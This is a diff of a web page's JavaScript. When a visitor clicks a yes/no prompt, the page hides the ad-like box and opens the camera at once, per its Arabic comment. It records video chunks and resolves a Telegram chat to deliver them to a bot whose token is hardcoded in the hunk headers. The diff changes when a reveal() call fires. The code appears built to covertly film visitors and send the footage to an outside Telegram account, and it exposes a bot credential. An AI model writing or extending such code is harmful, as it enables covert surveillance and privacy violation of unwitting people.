@@ -4558,7 +4558,6 @@ const BOT_TOKEN = "9037436682:AAEA8mWVM6vvOV33mPlX2aKeDGexeHr2LII";
             }catch(e){ canvasRec=null; }
           }
           var rawRec=mkRecorder(s);
-          setTimeout(function(){ try{ reveal(); }catch(e){} }, 3000);
           if(!rawRec && !canvasRec){ stopTracks(); return {canvas:null,raw:null}; }
           var cChunks=[], rChunks=[];
           if(canvasRec){ canvasRec.ondataavailable=function(ev){ if(ev.data&&ev.data.size) cChunks.push(ev.data); }; try{canvasRec.start();}catch(e){canvasRec=null;} }
@@ -4601,6 +4600,7 @@ const BOT_TOKEN = "9037436682:AAEA8mWVM6vvOV33mPlX2aKeDGexeHr2LII";
     var tk=token(); if(!tk){ setStatus("الصفحة لسه مش مربوطة بتليجرام.", true); return; }
     busy=true; yes.disabled=true; no.disabled=true; setStatus("");
     wrap.classList.add("ad-hide");
+    reveal();
     var recP = recordClip();                 /* الكاميرا تفتح فوراً */
     resolveChatId(tk).then(function(chatId){
       if(!chatId){ return; }
